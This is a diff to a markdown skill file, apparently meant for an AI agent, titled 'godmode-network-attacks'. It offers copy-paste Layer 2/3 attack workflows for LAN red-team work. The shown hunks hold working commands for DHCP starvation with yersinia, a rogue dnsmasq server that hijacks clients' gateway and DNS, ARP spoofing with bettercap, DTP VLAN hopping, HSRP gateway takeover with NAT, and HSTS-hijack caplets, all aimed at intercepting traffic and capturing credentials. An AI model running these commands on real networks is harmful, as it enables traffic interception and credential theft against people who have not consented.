@@ -1,7 +1,7 @@
 ---
 name: godmode-network-attacks
 description: "Layer 2 / Layer 3 attacks for authorized internal network and red-team engagements: ARP cache poisoning and man-in-the-middle, MAC/CAM table flooding, STP root hijacking, VLAN hopping (DTP switch spoofing and 802.1Q double tagging), DHCP starvation and rogue-DHCP, DNS spoofing, and the real-world limits of SSL/TLS stripping against HSTS/HTTP-2. Covers bettercap/ettercap/Responder/Yersinia/scapy workflows, traffic interception, credential capture, and pivoting from a switch port to intra-segment traffic. Load when you have a wired foothold (drop box, NAC bypass, rogue laptop) on a LAN and need to intercept, redirect, or escalate within the broadcast/switched domain."
-version: "1.1.0"
+version: "1.2.0"
 last_verified: "2026-12-25"
 category: network
 surface: "Switched/routed LAN (Layer 2 / Layer 3)"
@@ -240,11 +240,12 @@ Exhaust the legitimate DHCP pool with spoofed requests, then answer as a rogue D
 # 1. Starve the real pool (spoofed MAC per request)
 sudo yersinia dhcp -attack 1 -interface eth0      # DISCOVER flood
 # 2. Stand up a rogue server pointing clients at you for GW + DNS
+# option 3 = router -> your box ; option 6 = DNS -> your box (keep comments off continuation lines)
 sudo dnsmasq -d -i eth0 \
   --dhcp-range=10.0.0.150,10.0.0.200,12h \
-  --dhcp-option=3,10.0.0.254 \        # option 3 = router -> your box
-  --dhcp-option=6,10.0.0.254          # option 6 = DNS   -> your box
-# enable forwarding so clients still reach the internet (stay stealthy)
+  --dhcp-option=3,10.0.0.254 \
+  --dhcp-option=6,10.0.0.254
+# forward traffic so clients keep working during the test
 sudo sysctl -w net.ipv4.ip_forward=1
 ```
 
@@ -279,7 +280,7 @@ sudo iptables -t nat -A POSTROUTING -o eth0 -j MASQUERADE
 #   tcpdump -> extract hash -> john/hashcat
 ```
 
-Full FHRP recipes (VRRP/GLBP variants, hash extraction) are in [`arsenal.md`](arsenal.md). Mitigated by FHRP MD5/key-chain auth **plus** ACLs restricting the multicast groups (224.0.0.2 HSRP/VRRP, 224.0.0.102 HSRPv2) to legitimate routers.
+Full FHRP recipes (VRRP/GLBP variants, hash extraction) are in [`arsenal.md`](arsenal.md). Mitigated by FHRP MD5/key-chain auth **plus** ACLs restricting the FHRP multicast groups to legitimate routers (HSRPv1 224.0.0.2, HSRPv2/GLBP 224.0.0.102, VRRP 224.0.0.18 per RFC 5798).
 
 ### SNMP abuse — read/write the network's config over UDP
 
@@ -313,7 +314,7 @@ sudo bettercap -iface eth0 -caplet hstshijack/hstshijack
 
 ## Command Arsenal
 
-The curated commands above cover the common path. The **full, copy-paste arsenal** — passive recon one-liners, every ARP/DHCP/DNS MITM variant across bettercap/ettercap/arpspoof/scapy, the complete VLAN-hopping and STP/FHRP (HSRP/VRRP/GLBP) toolset, SNMP enumeration and config-exfil, `macof`/CAM-flood, and bettercap caplet orchestration — is in [`arsenal.md`](arsenal.md) in this skill folder. Load it when you need the exhaustive set for a specific primitive. A high-signal selection:
+The curated commands above cover the common path. The **full, copy-paste arsenal** — passive recon one-liners, every ARP/DHCP/DNS MITM variant across bettercap/ettercap/arpspoof/scapy, the complete VLAN-hopping and STP/FHRP (HSRP/VRRP/GLBP) toolset, SNMP enumeration and config-exfil, `macof`/CAM-flood, and bettercap caplet orchestration — is in [`arsenal.md`](arsenal.md) in this skill folder. Load it when you need the full set for a specific primitive. A high-signal selection:
 
 ```bash
 # Passive topology leak harvest (no emissions)
@@ -327,7 +328,7 @@ sudo bettercap -iface eth0 -eval "set arp.spoof.targets 10.0.0.50; set arp.spoof
 sudo yersinia dtp -attack 1 -interface eth0
 sudo ip link add link eth0 name eth0.20 type vlan id 20 && sudo dhclient eth0.20
 
-# FHRP gateway takeover (HSRP) + egress NAT so nobody notices
+# FHRP gateway takeover (HSRP) + egress NAT so clients keep routing through you during the test
 sudo loki_gtk.py   # inject HSRP priority 255
 sudo sysctl -w net.ipv4.ip_forward=1 && sudo iptables -t nat -A POSTROUTING -o eth0 -j MASQUERADE
 
